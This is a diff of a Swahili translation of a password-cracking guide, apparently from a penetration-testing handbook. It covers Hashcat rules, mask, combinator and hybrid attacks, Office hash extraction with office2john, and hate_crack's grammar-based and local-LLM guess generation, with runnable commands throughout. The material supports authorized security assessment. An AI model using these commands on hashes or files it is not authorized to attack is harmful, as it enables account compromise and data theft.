+Kanuni za Hashcat hutekeleza opcodes kutoka kushoto kwenda kulia. Hili ni rahisi kulisoma vibaya operesheni zinapotenda katika nafasi ya sifuri: `^e ^h ^t` huweka `e` mwanzoni, kisha `h`, halafu `t`, na hivyo hubadilisha `password` kuwa `thepassword`. Ubadilishaji hulinganisha baiti kwa kuzingatia herufi kubwa na ndogo, kwa hiyo kanuni kama `sa@` haibadilishi chochote kwa `A` kubwa. Jaribu kanuni usizozifahamu kwa maneno msingi wakilishi yenye herufi ndogo, herufi kubwa na mchanganyiko wa herufi kubwa na ndogo kabla ya kutumia muda wa GPU kuzitumia.<sup>[[6]](#references)[[9]](#references)</sup>
 
-[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) inaweza kuonyesha kila mteuliwa wa hatua ya kati na kutoa muhtasari wa mgawanyo wa opcode katika faili nzima ya kanuni. Idadi za opcode zilizohesabiwa bila kuendesha kanuni huonyesha kama faili hasa huongeza herufi mwishoni, huongeza herufi mwanzoni, hubadilisha herufi, au hupunguza urefu wa maandishi. Hazithibitishi kwamba kanuni itafichua nenosiri, lakini husaidia kuchagua mkusanyiko wa kanuni unaolingana na mifumo ya nywila iliyoonekana katika kundi lengwa.<sup>[[6]](#references)[[9]](#references)</sup>
+[HashcatRosetta](https://github.com/bandrel/HashcatRosetta) inaweza kuonyesha kila mgombea wa kati na kufupisha usambazaji wa opcode katika faili kamili ya kanuni. Hesabu tuli za opcode huonyesha iwapo faili huongeza zaidi herufi mwishoni, mwanzoni, huzibadilisha, au huzikata. Hazithibitishi kwamba kanuni itafichua nenosiri, lakini husaidia kuchagua seti ya kanuni inayolingana na mifumo ya nenosiri iliyoonekana katika kundi lengwa.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 uv tool install git+https://github.com/bandrel/HashcatRosetta.git
@@ -821,9 +821,9 @@ hashcat-rosetta --explain '^e ^h ^t' --baseword password
 hashcat-rosetta rules.rule --analyze-rules
 ```
 
-#### <span class="translation-source-anchor" id="punguza-sheria-zinazojirudia-kwa-kutumia-debug-logs"></span><span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Punguza kanuni zinazojirudia kwa kutumia kumbukumbu za utatuzi
+#### <span class="translation-source-anchor" id="reduce-redundant-rules-with-debug-logs"></span>Punguza kanuni zinazojirudia kwa kutumia kumbukumbu za utatuzi
 
-Hali ya utatuzi ya Hashcat hurekodi mabadiliko yanayofanywa na kanuni kando na matokeo ya kawaida ya hali na matokeo. Hali ya `4` huandika `baseword:rule:candidate`; hali ya `5` huongeza orodha ya maneno ya chanzo. Weka `--debug-file` kwa uwazi kila wakati. Vinginevyo, Hashcat hufungua `hashcat.debugfile` katika saraka yake ya wasifu, na kuelekeza upya stdout hunasa mtiririko wa konsoli badala ya rekodi hizi. Faili za utatuzi hufunguliwa katika hali ya kuongeza maudhui mwishoni, kwa hivyo ondoa au hamisha faili ya zamani kabla ya kipimo kipya na uilinde kwa sababu ina maneno msingi na maneno yanayojaribiwa katika maandishi wazi.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
+Hali ya utatuzi ya Hashcat hurekodi mabadiliko ya kanuni kando na matokeo ya kawaida ya hali na matokeo. Hali ya `4` huandika `baseword:rule:candidate`; hali ya `5` huongeza orodha ya maneno chanzo. Weka `--debug-file` wazi kila wakati. Vinginevyo, Hashcat hufungua `hashcat.debugfile` katika saraka yake ya wasifu, na kuelekeza stdout kunanasa mtiririko wa dashibodi badala ya rekodi hizi. Faili za utatuzi hufunguliwa katika hali ya kuongeza, kwa hiyo futa au zungusha faili ya zamani kabla ya kipimo kipya na ilinde kwa sababu ina maneno msingi na wagombea katika maandishi wazi.<sup>[[7]](#references)[[8]](#references)[[9]](#references)</sup>
 
 ```bash
 rm -f debug.txt
@@ -835,12 +835,12 @@ hashcat-rosetta debug.txt --wordlists --detail
 hashcat-rosetta debug.txt --export report.json --format json
 ```
 
-Tumia `frequency` kupata sheria zinazotumika mara nyingi zaidi, `basewords` kupima idadi ya ingizo tofauti yaliyoshughulikiwa, na `candidates` kuhesabu matokeo tofauti. Kupanga watahiniwa kwa kipaumbele kwa kawaida ndiyo hatua bora ya kuanzia unapopunguza sheria, kwa sababu sheria inayotumika mara nyingi bado inaweza kufanya ingizo mengi yatoe watahiniwa wale wale. Nakili sheria zenye thamani kubwa zaidi kwenye faili ndogo, iendeshe tena dhidi ya hash zilizobaki, kisha linganisha ripoti za kila uendeshaji. Modi `5` pia huonyesha kama kila wordlist ya chanzo inachangia maneno ya msingi yenye manufaa; lazimisha uchanganuzi kwa `--debug-mode 4` au `--debug-mode 5` pale alama za nukta mbili katika data zinapofanya utambuzi wa kiotomatiki usiwe wazi.<sup>[[6]](#references)[[9]](#references)</sup>
+Tumia `frequency` kutafuta kanuni zinazotumika mara nyingi zaidi, `basewords` kupima ufunikaji wa ingizo tofauti, na `candidates` kuhesabu matokeo tofauti. Kupanga wagombea kwa nafasi mara nyingi ndiyo sehemu bora ya kuanzia unapopunguza kanuni, kwa sababu kanuni inayotumika mara nyingi bado inaweza kuunganisha ingizo nyingi na kuwa wagombea wanaojirudia. Nakili kanuni zenye thamani ya juu zaidi kwenye faili ndogo, iendeshe tena dhidi ya heshi zilizosalia, na ulinganishe ripoti za kila uendeshaji. Hali ya `5` pia huonyesha iwapo kila orodha ya maneno chanzo inachangia maneno msingi yenye manufaa; lazimisha uchanganuzi kwa kutumia `--debug-mode 4` au `--debug-mode 5` wakati koloni kwenye data zinafanya ugunduzi wa kiotomatiki usiwe dhahiri.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Shambulio la **kuunganisha wordlist**
+- Shambulio la **kiunganishi cha orodha ya maneno**
 
-Inawezekana **kuunganisha wordlist 2 kuwa 1** kwa kutumia hashcat.\
-Ikiwa orodha ya 1 ilikuwa na neno **"hello"** na ya pili ilikuwa na mistari 2 yenye maneno **"world"** na **"earth"**, maneno `helloworld` na `helloearth` yatazalishwa.
+Inawezekana **kuunganisha orodha 2 za maneno kuwa 1** kwa kutumia hashcat.\
+Ikiwa orodha ya 1 ilikuwa na neno **"hello"** na ya pili ilikuwa na mistari 2 yenye maneno **"world"** na **"earth"**. Maneno `helloworld` na `helloearth` yatazalishwa.
 
 ```bash
 # This will combine 2 wordlists
@@ -853,20 +853,20 @@ hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt
 hashcat.exe -a 1 -m 1000 C:\Temp\ntlm.txt .\wordlist1.txt .\wordlist2.txt -j $- -k $!
 ```
 
-#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-mfano-wa-office-iliyosimbwa-kwa-njia-fiche"></span><span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Mashambulizi ya michanganyiko yanayoongozwa na sarufi (mfano wa Office iliyosimbwa kwa njia fiche)
+#### <span class="translation-source-anchor" id="grammar-driven-combinator-attacks-encrypted-office-example"></span>Mashambulizi ya kiunganishi yanayoongozwa na sarufi (mfano wa Office iliyosimbwa kwa njia fiche)
 
-Nenosiri linaweza kuwa refu na kuwa na aina kadhaa za herufi, lakini bado likawa na **nafasi finyu ya utafutaji yenye matokeo** linapofuata muundo unaojulikana. Kwa hati ya Office iliyosimbwa kwa njia fiche na kupatikana wakati wa tathmini iliyoidhinishwa, `office2john.py` hutoa rekodi ya kuthibitisha nenosiri; hii huwezesha kujaribu makisio kwenye mfumo wa karibu bila kufungiwa akaunti mtandaoni, kupunguzwa kwa kasi ya majaribio, au MFA. Haiondoi usimbaji fiche wa hati.<sup>[[2]](#references)[[5]](#references)</sup>
+Nenosiri linaweza kuwa refu na kuwa na aina kadhaa za herufi, lakini bado likawa na **nafasi ndogo ya utafutaji halisi** linapofuata sarufi inayojulikana. Kwa hati ya Office iliyosimbwa kwa njia fiche iliyopatikana wakati wa tathmini iliyoidhinishwa, `office2john.py` hutoa rekodi ya uthibitishaji wa nenosiri; hili huwezesha kubashiri ndani ya kifaa bila kufungiwa nje, kudhibitiwa kasi, au MFA ya mtandaoni. Hili halivunji usimbaji fiche wa hati.<sup>[[2]](#references)[[5]](#references)</sup>
 
-Ondoa sehemu ya jina la faili ambayo John huweka mwanzoni ili Hashcat ipokee rekodi ya uthibitishaji pekee:<sup>[[2]](#references)</sup>
+Ondoa sehemu ya jina la faili ambayo John huweka mwanzoni ili Hashcat ipokee kithibitishaji pekee:<sup>[[2]](#references)</sup>
 
 ```bash
 python3 /path/to/office2john.py secrets.xlsx | sed 's/^[^:]*://' > office.hash
 head -c 40 office.hash; echo
 ```
 
-Chagua `-m` kwa kutegemea kiambishi awali kilichotolewa badala ya kiendelezi cha faili. Hashcat huoanisha `$office$*2007*`, `$office$*2010*`, na `$office$*2013*` na modi `9400`, `9500`, na `9600`; rekodi za zamani za `$oldoffice$0/$1` na `$oldoffice$3/$4` hutumia modi `9700` na `9800`, mtawalia.<sup>[[3]](#references)</sup>
+Chagua `-m` kutoka kwenye kiambishi awali kilichotolewa, badala ya kiendelezi cha faili. Hashcat huweka `$office$*2007*`, `$office$*2010*`, na `$office$*2013*` kwenye modi `9400`, `9500`, na `9600`; rekodi za zamani za `$oldoffice$0/$1` na `$oldoffice$3/$4` hutumia modi `9700` na `9800`, mtawalia.<sup>[[3]](#references)</sup>
 
-Ikiwa taarifa zilizopatikana kutokana na matumizi ya nywila zilezile tena, sera, vidokezo, au watu wanaomfahamu mtumiaji zinaonyesha muundo kama `<word><number><optional !><word>`, tengeneza kiambishi awali kinachoweza kuorodheshwa kivyake kama kamusi ya kushoto. Mfano huu hujaribu nambari `0` hadi `99`; badilisha masafa na mbinu za kubadilisha kwa kutegemea ushahidi kutoka kwenye tathmini.<sup>[[5]](#references)</sup>
+Ikiwa taarifa kutokana na matumizi tena ya nywila, sera, vidokezo au watu wanaomfahamu mtumiaji zinaonyesha muundo kama `<word><number><optional !><word>`, tengeneza kiambishi awali kinachoweza kuorodheshwa kivyake kama kamusi ya kushoto. Mfano huu hujaribu nambari kuanzia `0` hadi `99`; badilisha masafa na mabadiliko kwa ushahidi kutoka kwenye tathmini.<sup>[[5]](#references)</sup>
 
 ```bash
 while IFS= read -r word; do
@@ -876,15 +876,15 @@ while IFS= read -r word; do
 done < words.txt > wordsAndNumbers.txt
 ```
 
-Modi ya mashambulizi ya Hashcat `1` huongeza kila mstari wa kamusi ya kulia kwenye kila mstari wa kamusi ya kushoto, kwa hivyo faili zenye mistari `L` na `R` huzalisha watahiniwa `L × R` kabla ya kutumia kanuni zozote. Amri ifuatayo ni mahsusi kwa rekodi ya zamani ya `$oldoffice$3/$4`; badilisha modi kwa miundo mingine ya Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
+Modi ya shambulio `1` ya Hashcat huongeza kila mstari wa kamusi ya kulia kwenye kila mstari wa kamusi ya kushoto, kwa hiyo faili zenye mistari `L` na `R` huzalisha watahiniwa `L × R` kabla ya kanuni zozote kutumika. Amri ifuatayo imekusudiwa mahsusi kwa rekodi ya zamani ya `$oldoffice$3/$4`; badilisha modi kwa miundo mingine ya Office.<sup>[[3]](#references)[[4]](#references)[[5]](#references)</sup>
 
 ```bash
 hashcat -m 9800 -a 1 office.hash wordsAndNumbers.txt english-88k-upper.txt
 ```
 
-Mtindo huu wa uchakataji wa awali unatumika pia kwa fomati nyingine zinazoweza kuthibitishwa bila mtandao: orodhesha tu matumizi yanayowezekana ya herufi kubwa, tarehe, vitenganishi, tarakimu au alama za uakifishaji kwa sehemu moja, kisha uiunganishe na sehemu iliyobaki badala ya kujaribu kwa brute force urefu wote uliobainishwa.<sup>[[4]](#references)[[5]](#references)</sup>
+Mbinu hii ya uchakataji wa awali inatumika pia kwa miundo mingine inayoweza kuthibitishwa nje ya mtandao: orodhesha tu matumizi yanayowezekana ya herufi kubwa, tarehe, vitenganishi, tarakimu au alama za uakifishaji kwa kipengele kimoja, kisha kiunganishe na kipengele kilichobaki badala ya kujaribu kwa nguvu urefu kamili unaodhaniwa.<sup>[[4]](#references)[[5]](#references)</sup>
 
-- **Shambulio la mask** (`-a 3`)
+- **Shambulio la maski** (`-a 3`)
 
 ```bash
 # Mask attack with simple mask
@@ -920,15 +920,15 @@ hashcat.exe -a 3 -m 1000 C:\Temp\ntlm.txt .\masks.hcmask
 
 #### <span class="translation-source-anchor" id="validate-hcmask-files-before-a-run"></span>Thibitisha faili za `.hcmask` kabla ya kuendesha
 
-Mstari wenye muundo usio sahihi unaweza kupotea miongoni mwa mask halali, kwa hiyo thibitisha faili nzima na keyspace yake inayokadiriwa kabla ya kuanzisha shambulio. HashcatRosetta huonyesha mstari wenye hitilafu na kurejesha hali isiyo sifuri ikiwa mask yoyote si halali, jambo linalofanya ukaguzi huu ufaae kwa script au CI.<sup>[[6]](#references)[[9]](#references)</sup>
+Mstari wenye hitilafu unaweza kupotea katikati ya maski halali, kwa hiyo thibitisha faili lote na nafasi yake ya funguo inayokadiriwa kabla ya kuanzisha shambulio. HashcatRosetta huripoti mstari wenye hitilafu na kurudisha hali isiyo sifuri ikiwa maski yoyote si halali, jambo linalofanya ukaguzi huu ufae kwa hati za kiotomatiki au CI.<sup>[[6]](#references)[[9]](#references)</sup>
 
 ```bash
 hashcat-rosetta masks.hcmask --verify-masks
 ```
 
-Usisanifishe faili za mask kwa kutumia vichanganuzi vya jumla vya CSV au maandishi. Hashcat inatumia seti maalum za herufi `?1` hadi `?8`, inachukulia `#` kuwa maoni tu ikiwa ni byte ya kwanza, na huondoa mifuatano ya escape ya backslash kwa mpito mmoja kabla ya kufasiri tokeni za `?`. Kwa hiyo, nafasi tupu mwanzoni kabla ya `#` ni data ya mask, na kutumia escape kunaweza kubadilisha ikiwa mfuatano ni maandishi halisi au tokeni ya seti ya herufi.<sup>[[6]](#references)[[9]](#references)</sup>
+Usisanifishe faili za maski kwa kutumia vichanganuzi vya jumla vya CSV au maandishi. Hashcat hutumia seti maalum za herufi `?1` hadi `?8`, huchukulia `#` kama maoni ikiwa tu ndiyo baiti ya kwanza, na huondoa mifululizo ya escape ya backslash kwa hatua moja kabla ya kufasiri tokeni za `?`. Kwa hiyo, nafasi nyeupe zinazoongoza kabla ya `#` ni data ya maski, na escape zinaweza kubadilisha ikiwa mfuatano ni herufi halisi au tokeni ya seti ya herufi.<sup>[[6]](#references)[[9]](#references)</sup>
 
-- Orodha ya maneno + Mask (`-a 6`) / Mask + Orodha ya maneno (`-a 7`) attack
+- Shambulio la Orodha ya Maneno + Maski (`-a 6`) / Maski + Orodha ya Maneno (`-a 7`)
 
 ```bash
 # Mask numbers will be appended to each word in the wordlist
@@ -938,9 +938,9 @@ hashcat.exe -a 6 -m 1000 C:\Temp\ntlm.txt \wordlist.txt ?d?d?d?d
 hashcat.exe -a 7 -m 1000 C:\Temp\ntlm.txt ?d?d?d?d \wordlist.txt
 ```
 
-#### <span class="translation-source-anchor" id="mizunguko-ya-hashcat-iliyofunzwa-kulenga-shabaha-kwa-kutumia-hate_crack"></span><span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Mizunguko ya Hashcat iliyofunzwa kwa lengwa kwa kutumia hate_crack
+#### <span class="translation-source-anchor" id="target-trained-hashcat-passes-with-hate_crack"></span>Mizunguko ya Hashcat iliyofunzwa kwa lengwa kwa kutumia hate_crack
 
-[hate_crack](https://github.com/trustedsec/hate_crack) huratibu mizunguko ya Hashcat kwenye kompyuta yako baada ya kuwa na faili la hash na kujua mode yake ya Hashcat. Hashcat yenyewe lazima isakinishwe kando. Nakili hazina pamoja na submodules, endesha `make`, kisha anza kikao shirikishi; mode ya mfano `1000` ni NTLM, si chaguo-msingi la matumizi yote. Nakala za hazina zilizopo zinahitaji `git submodule update --init --recursive` kabla ya kutumia chaguo za PCFG na PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
+[hate_crack](https://github.com/trustedsec/hate_crack) huratibu mizunguko ya ndani ya Hashcat baada ya kuwa na faili ya heshi na kujua modi yake ya Hashcat. Hashcat yenyewe lazima isakinishwe kando. Nakili hazina pamoja na submodules, endesha `make`, kisha anza kipindi shirikishi; modi ya mfano `1000` ni NTLM, si chaguo-msingi la kila hali. Nakili zilizopo zinahitaji `git submodule update --init --recursive` kabla ya kutumia chaguo za PCFG na PRINCE-LING.<sup>[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 git clone --recurse-submodules https://github.com/trustedsec/hate_crack.git
@@ -949,7 +949,7 @@ make
 hate_crack hashes.txt 1000
 ```
 
-**Jifunze sarufi kutokana na maandishi ya kawaida yaliyopatikana.** Endesha kwanza hatua ya kamusi/sheria, kisha funza `pcfg_cracker` kwa maandishi ya kawaida yanayohusiana na lengo. Weka `pcfgRuleset` katika `config.json` iwe mkusanyiko wa sheria uliofunzwa na uchague PCFG (menyu `20`) ili kutuma miundo inayowezekana kwa mtiririko hadi Hashcat, au PRINCE-LING (`21`) ili kuunda orodha ya msingi ya PRINCE inayoongozwa na sarufi. Weka mipaka kwa jenereta hizo mbili kwa kutumia `pcfgMaxCandidates` na `pcfgPrinceLingMaxCandidates`; hate_crack haikufunzikii sarufi. PCFG hujifunza uwezekano wa miundo kama vile neno la msingi likifuatiwa na tarakimu na alama, tofauti na sarufi isiyobadilika katika [mfano wa viunganishi](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
+**Jifunze sarufi kutokana na maandishi wazi yaliyorejeshwa.** Endesha mzunguko wa awali wa kamusi/kanuni, kisha ifunze `pcfg_cracker` kwa maandishi wazi yanayohusiana na lengwa. Weka `pcfgRuleset` katika `config.json` iwe kanuni iliyofunzwa, kisha chagua PCFG (menyu `20`) ili kutiririsha miundo inayowezekana kwenda Hashcat, au PRINCE-LING (`21`) ili kuunda orodha ya msingi ya PRINCE inayoongozwa na sarufi. Weka kikomo cha jenereta hizo mbili kwa kutumia `pcfgMaxCandidates` na `pcfgPrinceLingMaxCandidates`; hate_crack haikufunzi sarufi. PCFG hujifunza uwezekano wa miundo kama vile neno la msingi pamoja na tarakimu na alama, tofauti na sarufi isiyobadilika katika [mfano wa combinator](#grammar-driven-combinator-attacks-encrypted-office-example).<sup>[[10]](#references)[[13]](#references)[[14]](#references)</sup>
 
 ```bash
 cd pcfg_cracker
@@ -959,17 +959,17 @@ cd ..
 hate_crack hashes.txt 1000
 ```
 
-**Baini kanuni kwa kufanya uchanganuzi wa kinyume kutoka kwenye nywila zinazojulikana.** Spoonman (menyu `22`) huchukua mkusanyiko wa maandishi wazi, ikiwemo faili ya `.out` ya kipindi cha sasa ikiwa si tupu, na hubaini maneno ya msingi yenye herufi ndogo pamoja na kanuni za Hashcat zinazoweza kuunda upya nywila zilizopatikana. Hupanga kanuni kulingana na idadi ya nywila za mkusanyiko zinazoweza kuundwa upya kwa kila kanuni. Anza na kundi la kanuni zinazofunika 50% ya juu, na upanue tu ikiwa ongezeko la idadi ya michanganyiko inayoweza kujaribiwa lina sababu ya msingi; changanya maneno ya msingi yaliyobainishwa na orodha nyingine husika za maneno pale ambapo mzizi wa neno uliokosekana, badala ya badiliko lake, ndio unaopunguza uwezo wa kufunika nywila. Hashcat hukubali upeo wa vitendakazi 31 kwa kila kanuni, na alfabeti yake ya nafasi hushughulikia fahirisi `0`–`35` pekee; Spoonman hutumia neno la msingi halisi na kanuni isiyofanya mabadiliko wakati nywila haiwezi kuwakilishwa kwa mfumo huo. Mikusanyiko mikubwa sana inaweza kufikia kikomo cha kihesabu chake chenye ukomo wa kumbukumbu, kwa hiyo soma kiwango cha kufunika kilichoripotiwa badala ya kudhani kuwa nywila zote zimeundwa upya. Angalia [jinsi kanuni za Hashcat zinavyofanya kazi](#explain-and-profile-rule-files) kabla ya kutumia tena matokeo hayo kivyake.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
+**Spoonman hutengeneza sheria kwa kurudi nyuma kutoka kwa nywila zinazojulikana.** Spoonman (menyu `22`) huchukua mkusanyiko wa maandishi wazi, ikijumuisha faili ya sasa ya kipindi cha `.out` isiyo tupu, na kutengeneza maneno-msingi ya herufi ndogo pamoja na sheria za Hashcat zinazounda upya nywila zilizoonekana. Hupanga sheria kulingana na idadi ya nywila za mkusanyiko ambazo zinaweza kuzalisha. Anza na kiwango kinachofunika asilimia 50 ya juu, na panua tu ikiwa nafasi ya funguo inayoongezwa inahalalishwa; changanya maneno-msingi yaliyotokana na maneno mengine yanayofaa pale ambapo shina linalokosekana, badala ya ubadilishaji, ndilo linalopunguza ufunikaji. Hashcat hukubali kiwango cha juu cha vitendaji 31 kwa kila sheria, na alfabeti yake ya nafasi hushughulikia faharasa za `0`–`35` pekee; Spoonman hutumia neno-msingi halisi na sheria isiyofanya mabadiliko wakati nywila haiwezi kusimbuliwa. Mikusanyiko mikubwa sana inaweza kufikia kikomo cha kihesabu cha kumbukumbu iliyowekewa ukomo, kwa hiyo soma kiwango cha ufunikaji kilichoripotiwa badala ya kudhani kuwa uundaji upya umekamilika. Tazama [Tabia ya sheria za Hashcat](#explain-and-profile-rule-files) kabla ya kutumia tena matokeo kivyake.<sup>[[12]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Chagua zana ya kuzalisha kulingana na ushahidi uliopo.** OMEN (`13`) hufunza modeli ya mabadiliko kati ya herufi kwa kutumia orodha ya nywila na kuorodhesha nywila za kujaribu kwa mpangilio wa uwezekano, hadi kikomo kilichowekwa na `omenMaxCandidates`. Markov brute force (`15`) inaweza badala yake kuunda jedwali la `.hcstat2` kutoka kwenye nywila za `.out` zilizofumbuliwa kwa sasa au orodha iliyochaguliwa, kisha kujaribu mfululizo wa urefu unaoongezeka hatua kwa hatua. Wakati taarifa za lengo ni maandishi ya kawaida badala ya nywila, N-gram (`16`) huingiza mkusanyiko wa maandishi, ikiwemo ingizo la gzip, kwenye `ngramX.bin`; ukubwa wake chaguomsingi wa kundi ni tatu. Hizi ni njia mbadala, si nakala tatu za orodha ileile ya nywila za kujaribu.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
+**Chagua jenereta kulingana na ushahidi uliopo.** OMEN (`13`) hufunza modeli ya mabadiliko ya herufi kutoka kwenye orodha ya nywila na kuorodhesha makisio kulingana na uwezekano, kwa kikomo cha `omenMaxCandidates`. Brute force ya Markov (`15`) inaweza badala yake kuunda jedwali la `.hcstat2` kutoka kwa nywila zilizopasuliwa za `.out` za sasa au orodha iliyochaguliwa, kisha kujaribu masafa ya urefu yanayoongezeka hatua kwa hatua. Pale ambapo taarifa kuhusu lengwa ni maandishi badala ya nywila, N-gram (`16`) huingiza mkusanyiko, ikijumuisha ingizo la gzip, kwenye `ngramX.bin`; ukubwa chaguomsingi wa kundi ni tatu. Hizi ni njia mbadala, si nakala tatu za orodha ileile ya makisio.<sup>[[11]](#references)[[13]](#references)[[14]](#references)</sup>
 
-**Panua tu makundi madogo yenye uwezekano wa kufaa.** Permutation (`17`) hupanga upya kila herufi katika kila neno la ingizo, hivyo hata neno moja lenye herufi nane hutoa mipangilio `8!`. Combipow (`19`) hutoa michanganyiko isiyo tupu ya sehemu za kundi dogo la maneno ya kirai cha nywila; `-s` huingiza nafasi, na zana hukataa ingizo lenye mistari zaidi ya 63. Combinator (`6`) inaweza kuunganisha orodha nyingi za maneno kwa vitenganishi kupitia `--sepFill`; uunganishaji wa kawaida wa orodha mbili tayari unashughulikiwa na [combinator ya asili ya Hashcat](#hashcat-attacks) iliyo hapo juu.<sup>[[13]](#references)[[14]](#references)</sup>
+**Panua vikundi vidogo vinavyowezekana pekee.** Permutation (`17`) hupanga upya kila herufi katika kila neno la ingizo, kwa hiyo hata neno moja lenye herufi nane hutoa mipangilio `8!`. Combipow (`19`) hutoa michanganyiko ya sehemu isiyo tupu kutoka kwenye kundi dogo la maneno ya kauli-siri; `-s` huingiza nafasi na zana hukataa zaidi ya mistari 63 ya ingizo. Combinator (`6`) inaweza kuunganisha orodha nyingi za maneno kwa vitenganishi kupitia `--sepFill`; uunganishaji wa kawaida wa orodha mbili unashughulikiwa na [combinator asilia ya Hashcat](#hashcat-attacks) hapo juu.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Weka kikomo cha rasilimali kwa mashambulizi yanayotumia matokeo kama mrejesho.** Fingerprint (`5`) hupanua hatua kwa hatua nywila mpya zilizofumbuliwa kwa kutumia urefu wa vipande unaoongezeka, badala ya kupanua tena mkusanyiko mzima kila mzunguko; kizingiti chake cha idadi ya michanganyiko inayoweza kujaribiwa huruka jaribio la `-a 1` ikiwa ni kubwa kupita kiasi. Hybrid (`7`) hujaribu kwanza nyongeza za `?s?d` zinazohitaji rasilimali chache kabla ya kutumia mask pana zaidi za `?a` za kuongeza mwanzoni au mwishoni, huku `hcatHybridMaxRuntime` ikiweka kikomo cha uendeshaji. Hili ni muhimu kwa sababu gharama ya jaribio la hybrid ni ukubwa wa orodha ya maneno ukizidishwa kwa idadi ya michanganyiko ya mask, hivyo mask pana inayotumiwa dhidi ya orodha kubwa inaweza kuzidi kwa mbali gharama ya majaribio ya awali.<sup>[[13]](#references)[[14]](#references)</sup>
+**Panga mashambulizi kulingana na mrejesho.** Fingerprint (`5`) hupanua kwa kurudiwa nywila mpya zilizopasuliwa kwa urefu wa vipande unaoongezeka, badala ya kupanua tena mkusanyiko mzima kila raundi; kizingiti chake cha nafasi ya funguo ya michanganyiko huruka jaribio la `-a 1` lililo kubwa kupita kiasi. Hybrid (`7`) hujaribu mapambo ya gharama nafuu zaidi ya `?s?d` kabla ya vinyago vipana vya kuongeza mwanzo/mwisho vya `?a`, huku `hcatHybridMaxRuntime` ikiweka kikomo cha muda wa uendeshaji. Hili ni muhimu kwa sababu gharama ya jaribio mseto ni ukubwa wa orodha ya maneno ukizidishwa kwa nafasi ya kinyago, kwa hiyo kinyago kipana dhidi ya orodha kubwa kinaweza kuzidi sana gharama ya majaribio ya awali.<sup>[[13]](#references)[[14]](#references)</sup>
 
-**Zalisha nywila za kujaribu kutoka kwenye nywila zilizopatikana kwa kutumia LLM ya ndani.** Baada ya jaribio la awali kutoa `<hashfile>.out` isiyo tupu, shambulizi la LLM la hate_crack (menyu kuu `12`, menyu ndogo ya **Nywila zilizofumbuliwa** `3`) linaweza kubaini maneno ya msingi, miaka, viambishi vya mwisho na matumizi ya herufi kubwa na ndogo vinavyohusiana na lengo, kisha kuwasilisha nywila mpya za kujaribu kwa Hashcat. Mikusanyiko midogo inaweza kujumuisha nywila za maandishi wazi zilizopatikana katika kidokezo kinachopelekwa kwa modeli; mikusanyiko mikubwa badala yake hufupishwa kuwa takwimu. Hii hutumia mifumo iliyobainika kuunda uwezekano mpya badala ya kurudia tu [kanuni](#explain-and-profile-rule-files) au [mask](#hashcat-attacks) zilizowekwa hapo juu.<sup>[[13]](#references)[[14]](#references)</sup>
+**Tengeneza makisio kutoka kwa nywila zilizopatikana kwa kutumia LLM ya ndani.** Baada ya jaribio la awali kutoa faili ya `<hashfile>.out` isiyo tupu, shambulizi la LLM la hate_crack (menyu kuu `12`, menyu ndogo ya **Nywila zilizopasuliwa** `3`) linaweza kubaini maneno-msingi mahususi kwa lengwa, miaka, viambishi tamati na matumizi ya herufi kubwa/ndogo, kisha kuwasilisha makisio mapya kwa Hashcat. Mikusanyiko midogo inaweza kujumuisha maandishi wazi yaliyopatikana ndani ya kidokezo cha modeli; mikusanyiko mikubwa zaidi hufupishwa kuwa takwimu badala yake. Hii hujumlisha desturi zilizoonekana badala ya kurudia tu [sheria](#explain-and-profile-rule-files) au [vinyago](#hashcat-attacks) vilivyowekwa hapo juu.<sup>[[13]](#references)[[14]](#references)</sup>
 
-Sanidi modeli ya ndani ya Ollama ambayo tayari inahudumiwa ndani ya `.env` ya hate_crack; haipakui modeli hiyo kiotomatiki. `OLLAMA_NO_CLOUD=true` hukataa modeli zenye alama ya cloud na anwani za endpoint zilizo nje ya eneo husika. Endpoint ya localhost pekee haitoshi: Ollama inaweza kupitisha maombi ya modeli ya `-cloud` kwa seva ya mbali, na vidokezo vinaweza kuwa na nywila za maandishi wazi zilizopatikana au takwimu za mkusanyiko. Mpangilio huu bado huruhusu endpoint za mtandao binafsi na hauwezi kuondoa uwezekano wa proxy ya usafirishaji wa data, kwa hiyo thibitisha njia inayotumiwa na modeli kutoa majibu kabla ya kutuma data ya mteja.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
+Sanidi modeli ya Ollama ya ndani ambayo tayari inahudumiwa katika `.env` ya hate_crack; haipakui modeli kiotomatiki. `OLLAMA_NO_CLOUD=true` hukataa modeli zilizoainishwa kuwa za wingu na anwani za vituo vya mwisho vilivyo nje ya mtandao wa ndani. Kutumia kituo cha mwisho cha localhost pekee hakutoshi: Ollama inaweza kuelekeza modeli ya `-cloud` kwa seva ya mbali, na vidokezo vinaweza kuwa na maandishi wazi yaliyopatikana au takwimu za mkusanyiko. Mpangilio huu bado huruhusu vituo vya mwisho vya mtandao binafsi na hauwezi kuondoa uwezekano wa proksi ya usafirishaji, kwa hiyo hakiki njia ya uelekezaji kabla ya kutuma data ya mteja.<sup>[[13]](#references)[[14]](#references)[[15]](#references)</sup>
 
 ```dotenv
 LLM_BACKEND=ollama
@@ -983,7 +983,7 @@ hate_crack hashes.txt 1000
 # Select 12 (LLM Attack), then 3 (Cracked passwords).
 ```
 
-Linganisha idadi ya maneno teule yanayozalishwa na majaribio ya gharama nafuu zaidi yanayotumia rule, mask, na modeli iliyofundishwa kwa shabaha kabla ya kutenga bajeti kubwa zaidi. Modeli huzalisha makisio; Hashcat bado huyajaribu dhidi ya hash.<sup>[[13]](#references)[[14]](#references)</sup>
